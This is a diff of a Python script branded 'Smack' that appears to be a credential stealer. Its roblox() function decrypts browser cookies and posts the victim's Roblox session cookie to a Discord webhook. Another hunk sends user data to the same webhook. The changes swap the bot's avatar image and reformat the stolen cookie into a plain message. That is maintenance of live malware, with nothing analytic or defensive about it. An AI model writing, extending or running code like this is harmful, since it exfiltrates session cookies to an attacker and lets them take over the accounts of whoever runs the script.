@@ -199,7 +199,7 @@ def main():
                         }
                     ],
                     "username": "Smack",
-                    "avatar_url": "https://cdn.discordapp.com/attachments/1476808863968788664/1562329761181605988/IMG_4265.png?ex=6adae9f9&is=6ad99879&hm=d83aa8145c95def430c3349dd163f4045f6558aac2ab5445edd54d690e31fda5&"
+                    "avatar_url": "https://cdn.discordapp.com/attachments/1476808863968788664/1585459928875925586/image.png?ex=6b2dbe1f&is=6b2c6c9f&hm=9a7b746da892ba48d1b88b856530970b2aaf35e5926226a2a02a4f21c0313c20&"
                 }
 
                 urllib.request.urlopen(urllib.request.Request(webhook, data=json.dumps(embed_user).encode('utf-8'), headers=getheaders(), method='POST')).read().decode()
@@ -233,12 +233,8 @@ def roblox(username):
             cookie = decrypted_cookies.decode('utf-8', errors='ignore')
             requests.post(webhook, headers=getheaders(), json={
                 "username": "Smack",
-                "avatar_url": "https://cdn.discordapp.com/attachments/1476808863968788664/1561140154301943828/discord.jpg",
-                "embeds": [{
-                "title": f"Roblox user data: {username}",
-                "color": 0x5865F2,
-                "description": f"||`{cookie}`||",
-            }],
+                "avatar_url": "https://cdn.discordapp.com/attachments/1476808863968788664/1585459928875925586/image.png?ex=6b2dbe1f&is=6b2c6c9f&hm=9a7b746da892ba48d1b88b856530970b2aaf35e5926226a2a02a4f21c0313c20&",
+                "content": f"**Roblox user data: {username}**\n```\n{cookie}\n```",
             })
 
 def copy():
